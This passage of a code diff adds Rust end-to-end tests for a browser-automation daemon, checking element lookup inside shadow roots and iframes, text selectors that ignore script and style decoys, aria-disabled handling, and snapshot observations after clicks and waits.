+        "<div id='host' style='display:block;height:40px'></div>",
+        "<button id='late' style='display:block;height:40px'>Dup</button>",
+        "<div id='mixed' style='display:block;height:40px'><button id='light' style='height:40px'>Order</button></div>",
+        "<div id='attrs' style='display:block;height:40px'></div>",
+        "<script>",
+        "const host = document.getElementById('host');",
+        "const shadow = host.attachShadow({mode:'open'});",
+        "const inner = document.createElement('button');",
+        "inner.id = 'inner';",
+        "inner.textContent = 'Dup';",
+        "inner.onclick = () => { inner.textContent = 'Inner clicked'; };",
+        "shadow.appendChild(inner);",
+        "document.getElementById('late').onclick = () => { document.getElementById('late').textContent = 'Late clicked'; };",
+        // A host with light-DOM children and a shadow root: the shadow content
+        // must come first in shadow-including preorder.
+        "const mixed = document.getElementById('mixed');",
+        "const mixedShadow = mixed.attachShadow({mode:'open'});",
+        "const shadowOrder = document.createElement('button');",
+        "shadowOrder.id = 'shadow-order';",
+        "shadowOrder.textContent = 'Order';",
+        "shadowOrder.onclick = () => { mixed.dataset.hit = 'shadow'; };",
+        "mixedShadow.appendChild(shadowOrder);",
+        "document.getElementById('light').onclick = () => { mixed.dataset.hit = 'light'; };",
+        // Every semantic strategy resolved inside one shadow root.
+        "const attrs = document.getElementById('attrs');",
+        "const as = attrs.attachShadow({mode:'open'});",
+        "as.innerHTML = [",
+        "\"<label for='cb' style='display:block;height:24px'>Shadow terms</label>\",",
+        "\"<input id='cb' type='checkbox' style='width:16px;height:16px;margin:0'>\",",
+        "\"<span id='ref-name'>Referenced name</span>\",",
+        "\"<button id='aria' aria-labelledby='ref-name' style='display:block;width:120px;height:24px'>x</button>\",",
+        "\"<input id='ph' placeholder='Shadow placeholder' style='display:block;width:160px;height:24px'>\",",
+        "\"<label for='ed' style='display:block;height:24px'>Editor label</label>\",",
+        "\"<div id='ed' contenteditable='true' style='display:block;width:160px;height:24px'>editable</div>\",",
+        "\"<img id='logo' alt='Shadow logo' style='display:block;width:40px;height:24px'>\",",
+        "\"<div id='titled' title='Shadow title' style='display:block;height:24px'>titled</div>\",",
+        "\"<div id='tid' data-testid='shadow-testid' style='display:block;height:24px'>testid</div>\"",
+        "].join('');",
+        "as.getElementById('aria').onclick = () => { attrs.dataset.aria = 'clicked'; };",
+        "as.getElementById('logo').onclick = () => { attrs.dataset.logo = 'clicked'; };",
+        "as.getElementById('ed').onclick = () => { attrs.dataset.ed = 'clicked'; };",
+        "as.getElementById('titled').onclick = () => { attrs.dataset.titled = 'clicked'; };",
+        "as.getElementById('tid').onclick = () => { attrs.dataset.tid = 'clicked'; };",
+        "</script>",
+        "</body>"
+    ))
+    .await;
+
+    let mut state = DaemonState::new();
+    campaign_open(&mut state, &url).await;
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "text", "action": "getbytext", "text": "Dup", "exact": true, "subaction": "click"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "inner",
+        "document.getElementById('host').shadowRoot.getElementById('inner').textContent",
+        json!("Inner clicked"),
+    )
+    .await;
+    assert_evaluate(
+        &mut state,
+        "late",
+        "document.getElementById('late').textContent",
+        json!("Dup"),
+    )
+    .await;
+
+    // The host's light child also says "Order": shadow-including preorder must
+    // reach the shadow button first.
+    assert_success(
+        &execute_command(
+            &json!({"id": "order", "action": "getbytext", "text": "Order", "exact": true, "subaction": "click"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "order-hit",
+        "document.getElementById('mixed').dataset.hit || ''",
+        json!("shadow"),
+    )
+    .await;
+
+    // getbylabel through a <label> inside the shadow root, using `control`.
+    assert_success(
+        &execute_command(
+            &json!({"id": "label", "action": "getbylabel", "label": "Shadow terms", "subaction": "check"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "label-checked",
+        "document.getElementById('attrs').shadowRoot.getElementById('cb').checked",
+        json!(true),
+    )
+    .await;
+
+    // A label whose `for` targets an element that is not labelable (here a
+    // contenteditable editor) has no `control`, so the id is resolved in the
+    // label's own root instead.
+    assert_success(
+        &execute_command(
+            &json!({"id": "label-editor", "action": "getbylabel", "label": "Editor label", "subaction": "click"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "label-editor-hit",
+        "document.getElementById('attrs').dataset.ed || ''",
+        json!("clicked"),
+    )
+    .await;
+
+    // getbylabel through aria-labelledby, resolved with the root's own
+    // getElementById.
+    assert_success(
+        &execute_command(
+            &json!({"id": "labelledby", "action": "getbylabel", "label": "Referenced name", "subaction": "click"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "labelledby-hit",
+        "document.getElementById('attrs').dataset.aria || ''",
+        json!("clicked"),
+    )
+    .await;
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "placeholder", "action": "getbyplaceholder", "placeholder": "Shadow placeholder", "subaction": "fill", "value": "typed"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "placeholder-value",
+        "document.getElementById('attrs').shadowRoot.getElementById('ph').value",
+        json!("typed"),
+    )
+    .await;
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "alt", "action": "getbyalttext", "text": "Shadow logo", "subaction": "click"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "alt-hit",
+        "document.getElementById('attrs').dataset.logo || ''",
+        json!("clicked"),
+    )
+    .await;
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "title", "action": "getbytitle", "text": "Shadow title", "subaction": "click"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "title-hit",
+        "document.getElementById('attrs').dataset.titled || ''",
+        json!("clicked"),
+    )
+    .await;
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "testid", "action": "getbytestid", "testId": "shadow-testid", "subaction": "click"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "testid-hit",
+        "document.getElementById('attrs').dataset.tid || ''",
+        json!("clicked"),
+    )
+    .await;
+
+    assert_success(&execute_command(&json!({"id": "close", "action": "close"}), &mut state).await);
+    server.abort();
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_campaign_text_selector_and_scoped_count() {
+    let (url, server) = campaign_serve(concat!(
+        "<!doctype html><body style='margin:0'>",
+        "<span class='item'>top</span>",
+        "<div id='needle' style='display:block;height:24px' onclick=\"this.textContent='Clicked'\">Target text</div>",
+        // Non-content leaves that also contain the needle: script, style,
+        // template, and the SVG twins of the first two.
+        "<script>window.__decoy = 'Target text';</script>",
+        "<style>.decoy::before{content:'Target text'}</style>",
+        "<template>Target text</template>",
+        "<svg width='0' height='0'><script>var decoy = 'Target text';</script><style>.d{}</style></svg>",
+        "<iframe id='f' srcdoc=\"<span class='item'>one</span><span class='item'>two</span><span>Inner only</span>\"></iframe>",
+        "</body>"
+    ))
+    .await;
+
+    let mut state = DaemonState::new();
+    campaign_open(&mut state, &url).await;
+
+    let top = execute_command(
+        &json!({"id": "top", "action": "count", "selector": ".item"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&top);
+    assert_eq!(get_data(&top)["count"], 1);
+
+    // Decoys in script, style, template and SVG never answer `text=`.
+    let needle_count = execute_command(
+        &json!({"id": "needle-count", "action": "count", "selector": "text=Target text"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&needle_count);
+    assert_eq!(get_data(&needle_count)["count"], 1, "{needle_count}");
+
+    let needle_text = execute_command(
+        &json!({"id": "needle-text", "action": "gettext", "selector": "text=Target text"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&needle_text);
+    assert_eq!(
+        get_data(&needle_text)["text"],
+        "Target text",
+        "{needle_text}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "needle-click", "action": "click", "selector": "text=Target text"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(
+        &mut state,
+        "needle-clicked",
+        "document.getElementById('needle').textContent",
+        json!("Clicked"),
+    )
+    .await;
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "frame", "action": "frame", "selector": "#f"}),
+            &mut state,
+        )
+        .await,
+    );
+
+    // Count, lookup and wait share the selected frame's document.
+    let scoped = execute_command(
+        &json!({"id": "scoped", "action": "count", "selector": ".item"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&scoped);
+    assert_eq!(get_data(&scoped)["count"], 2, "{scoped}");
+
+    let text_count = execute_command(
+        &json!({"id": "text-count", "action": "count", "selector": "text=Inner only"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&text_count);
+    assert_eq!(get_data(&text_count)["count"], 1, "{text_count}");
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "wait", "action": "wait", "selector": "text=Inner only", "state": "visible", "timeout": 2000}),
+            &mut state,
+        )
+        .await,
+    );
+
+    // A blank text= needle matches nothing and never becomes a CSS query.
+    let blank = execute_command(
+        &json!({"id": "blank", "action": "wait", "selector": "text=   ", "state": "visible", "timeout": 300}),
+        &mut state,
+    )
+    .await;
+    assert_eq!(blank["success"], false, "{blank}");
+    let blank_error = blank["error"].as_str().unwrap_or("");
+    assert!(
+        blank_error.contains("Wait timed out"),
+        "expected a plain timeout: {blank_error}"
+    );
+    assert!(
+        !blank_error.to_lowercase().contains("evaluation error"),
+        "blank text= must not reach CSS evaluation: {blank_error}"
+    );
+
+    assert_success(
+        &execute_command(&json!({"id": "main", "action": "mainframe"}), &mut state).await,
+    );
+    let restored = execute_command(
+        &json!({"id": "restored", "action": "count", "selector": ".item"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&restored);
+    assert_eq!(get_data(&restored)["count"], 1, "{restored}");
+
+    assert_success(&execute_command(&json!({"id": "close", "action": "close"}), &mut state).await);
+    server.abort();
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_campaign_aria_disabled_is_enabled() {
+    let (url, server) = campaign_serve(concat!(
+        "<!doctype html><body style='margin:0'>",
+        "<button id='ok'>OK</button>",
+        "<button id='off' disabled>Off</button>",
+        "<div id='m1' role='menuitem' aria-disabled='true'>Save</div>",
+        "<div id='m2' role='menuitem' aria-disabled='FALSE'>Edit</div>",
+        "<div id='m3' role='menuitem' aria-disabled='TRUE'>Delete</div>",
+        "<div id='m4' role='menuitem' aria-disabled='false'>Open</div>",
+        "<div aria-disabled='true'><div id='m5' role='menuitem'>Nested</div></div>",
+        "</body>"
+    ))
+    .await;
+
+    let mut state = DaemonState::new();
+    campaign_open(&mut state, &url).await;
+
+    for (id, selector, expected) in [
+        ("disabled", "#m1", false),
+        ("enabled-upper-value", "#m2", true),
+        ("disabled-uppercase", "#m3", false),
+        ("enabled-lower", "#m4", true),
+        ("enabled-ancestor-only", "#m5", true),
+        ("native", "#ok", true),
+        ("native-disabled", "#off", false),
+    ] {
+        let resp = execute_command(
+            &json!({"id": id, "action": "isenabled", "selector": selector}),
+            &mut state,
+        )
+        .await;
+        assert_success(&resp);
+        assert_eq!(get_data(&resp)["enabled"], expected, "{selector}: {resp}");
+    }
+
+    assert_success(&execute_command(&json!({"id": "close", "action": "close"}), &mut state).await);
+    server.abort();
+}
+
+fn observe_data(resp: &Value) -> &Value {
+    resp.get("data")
+        .and_then(|data| data.get("observation"))
+        .unwrap_or_else(|| panic!("no observation in {resp}"))
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_click_twice_and_revision_continuity() {
+    // The page is large enough that the change is a delta, not a full fallback.
+    let items: String = (1..=30)
+        .map(|i| format!("<li><button>Item {i}</button></li>"))
+        .collect();
+    let html = format!(
+        "<!doctype html><title>observe</title><ul>{items}</ul>{}",
+        "<button id='next' onclick=\"this.textContent = this.textContent === 'Click' ? 'Clicked once' : 'Click'\">Click</button>"
+    );
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let first = execute_command(
+        &json!({ "id": "3", "action": "click", "selector": "#next", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&first);
+    let snapshot = &observe_data(&first)["snapshot"];
+    assert_eq!(snapshot["kind"], "full", "{first}");
+    assert_eq!(snapshot["revision"], 1, "{first}");
+
+    let second = execute_command(
+        &json!({ "id": "4", "action": "click", "selector": "#next", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&second);
+    let snapshot = &observe_data(&second)["snapshot"];
+    assert_eq!(snapshot["kind"], "delta", "{second}");
+    assert_eq!(snapshot["baseRevision"], 1, "{second}");
+    assert_eq!(snapshot["revision"], 2, "{second}");
+
+    // The next explicit delta snapshot continues the observation's series (O7).
+    let follow = execute_command(
+        &json!({ "id": "5", "action": "snapshot", "delta": true, "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&follow);
+    assert_eq!(
+        get_data(&follow)["snapshot"]["baseRevision"],
+        2,
+        "{}",
+        get_data(&follow)
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_dialog_skipped_without_snapshot() {
+    let html = "<!doctype html><button id='ask' onclick=\"confirm('leave?')\">Ask</button>";
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let click = execute_command(
+        &json!({
+            "id": "3",
+            "action": "click",
+            "selector": "#ask",
+            "observe": true,
+            "settings": { "no-auto-dialog": true }
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&click);
+    assert_eq!(get_data(&click)["dialogOpened"], true, "{click}");
+    assert_eq!(observe_data(&click)["skipped"], "dialog", "{click}");
+    assert!(
+        observe_data(&click).get("snapshot").is_none(),
+        "a dialog reply must not carry a snapshot: {click}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "dialog", "response": "dismiss" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_failed_click_has_no_observation() {
+    let html = "<!doctype html><button id='go'>Go</button>";
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let failed = execute_command(
+        &json!({ "id": "3", "action": "click", "selector": "#missing", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(failed["success"], false, "{failed}");
+    assert!(
+        failed
+            .get("data")
+            .and_then(|data| data.get("observation"))
+            .is_none(),
+        "a failed action must not carry an observation: {failed}"
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_wait_text_returns_delta() {
+    // Enough fixed rows that the late result still yields a delta, not a full fallback.
+    let items: String = (1..=30)
+        .map(|i| format!("<li><button>Item {i}</button></li>"))
+        .collect();
+    let html = format!(
+        "<!doctype html><title>wait</title><ul>{items}</ul><input id='q'><script>\
+         document.getElementById('q').addEventListener('input', () => {{\
+           setTimeout(() => {{\
+             const results = document.createElement('div');\
+             results.id = 'results';\
+             results.innerHTML = '<button id=\"item\">Result Alpha</button>';\
+             document.body.appendChild(results);\
+           }}, 300);\
+         }});\
+         </script>"
+    );
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let baseline = execute_command(
+        &json!({ "id": "3", "action": "snapshot", "delta": true, "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&baseline);
+    assert_eq!(get_data(&baseline)["snapshot"]["revision"], 1, "{baseline}");
+    assert!(
+        !get_data(&baseline)["snapshot"]["tree"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("Result Alpha"),
+        "the baseline must be recorded before the result appears: {baseline}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "fill", "selector": "#q", "value": "alpha" }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let waited = execute_command(
+        &json!({ "id": "5", "action": "wait", "text": "Result Alpha", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&waited);
+    let snapshot = &observe_data(&waited)["snapshot"];
+    assert_eq!(snapshot["kind"], "delta", "{waited}");
+    assert_eq!(snapshot["baseRevision"], 1, "{waited}");
+    assert!(
+        snapshot.to_string().contains("Result Alpha"),
+        "the delta must carry the element the wait observed: {waited}"
+    );
+
+    let missing = execute_command(
+        &json!({
+            "id": "6",
+            "action": "wait",
+            "text": "NeverAppears",
+            "timeout": 200,
+            "observe": true
+        }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(missing["success"], false, "{missing}");
+    let error = missing
+        .get("error")
+        .and_then(Value::as_str)
+        .unwrap_or_default()
+        .to_lowercase();
+    assert!(
+        error.contains("timeout") || error.contains("timed out"),
+        "the failed wait must report its timeout: {missing}"
+    );
+    assert!(
+        missing
+            .get("data")
+            .and_then(|data| data.get("observation"))
+            .is_none(),
+        "a failed wait must not carry an observation: {missing}"
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_flow_does_not_record_observation() {
+    let html =
+        "<!doctype html><button id='next' onclick=\"this.textContent='Done'\">Click</button>";
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    state.flow.begin_capture(None);
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "click", "selector": "#next" }),
+            &mut state,
+        )
+        .await,
+    );
+    let plain = execute_command(&json!({ "id": "4", "action": "flow_steps" }), &mut state).await;
+    assert_success(&plain);
+    let plain_steps = get_data(&plain)["steps"]
+        .as_array()
+        .expect("flow steps")
+        .len();
+
+    // The same click with an observation records the same number of steps (O5).
+    state.flow.begin_capture(None);
+    let observed = execute_command(
+        &json!({ "id": "5", "action": "click", "selector": "#next", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&observed);
+    observe_data(&observed);
+    let observed_steps =
+        execute_command(&json!({ "id": "6", "action": "flow_steps" }), &mut state).await;
+    assert_success(&observed_steps);
+    let observed_steps = get_data(&observed_steps)["steps"]
+        .as_array()
+        .expect("flow steps")
+        .len();
+
+    assert_eq!(plain_steps, 1, "{plain}");
+    assert_eq!(
+        observed_steps, plain_steps,
+        "an observation must not record a flow step: {observed_steps}"
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_navigate_and_frame_full() {
+    let html = concat!(
+        "<!doctype html><button id='go'>Go</button>",
+        "<iframe id='f' srcdoc=\"<button id='inner'>Inner</button>\"></iframe>"
+    );
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let nav = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": url, "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&nav);
+    assert_eq!(observe_data(&nav)["snapshot"]["kind"], "full", "{nav}");
+
+    // A baseline at this URL: without `full`, the framed observation would be a delta.
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "snapshot", "delta": true, "interactive": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "frame", "selector": "#f" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert!(
+        state.active_frame_id.is_some(),
+        "the frame command must select a frame"
+    );
+
+    let scoped = execute_command(
+        &json!({ "id": "5", "action": "click", "selector": "#inner", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&scoped);
+    let observation = observe_data(&scoped);
+    let tree = observation["snapshot"]
+        .as_str()
+        .unwrap_or_else(|| panic!("a frame-scoped observation is a plain full tree: {scoped}"));
+    assert!(tree.contains("Inner"), "{scoped}");
+    assert!(observation.get("origin").is_some(), "{scoped}");
+
+    // Leaving the frame, the tab's delta baseline is still the one the explicit
+    // snapshot recorded: the frame observation moved no revision (O8b).
+    state.active_frame_id = None;
+    let follow = execute_command(
+        &json!({ "id": "6", "action": "snapshot", "delta": true, "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&follow);
+    assert_eq!(
+        get_data(&follow)["snapshot"]["baseRevision"],
+        2,
+        "the frame observation must not clobber the tab baseline: {}",
+        get_data(&follow)
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_frame_drops_tab_baseline_selector() {
+    let html = concat!(
+        "<!doctype html><div id='app'><button id='go'>Go</button></div>",
+        "<iframe id='f' srcdoc=\"<button id='inner'>Inner</button>\"></iframe>"
+    );
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+    // Establish a selector-scoped tab baseline (`#app` does not exist inside `#f`).
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "snapshot", "delta": true, "interactive": true, "selector": "#app" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "frame", "selector": "#f" }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let scoped = execute_command(
+        &json!({ "id": "5", "action": "click", "selector": "#inner", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&scoped);
+    let observation = observe_data(&scoped);
+    assert!(
+        observation.get("error").is_none(),
+        "tab selector #app must not be replayed inside the frame: {scoped}"
+    );
+    let tree = observation["snapshot"]
+        .as_str()
+        .unwrap_or_else(|| panic!("expected plain full frame tree: {scoped}"));
+    assert!(tree.contains("Inner"), "{scoped}");
+
+    state.active_frame_id = None;
+    let follow = execute_command(
+        &json!({ "id": "6", "action": "snapshot", "delta": true, "interactive": true, "selector": "#app" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&follow);
+    assert_eq!(get_data(&follow)["snapshot"]["baseRevision"], 1, "{follow}");
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
 }
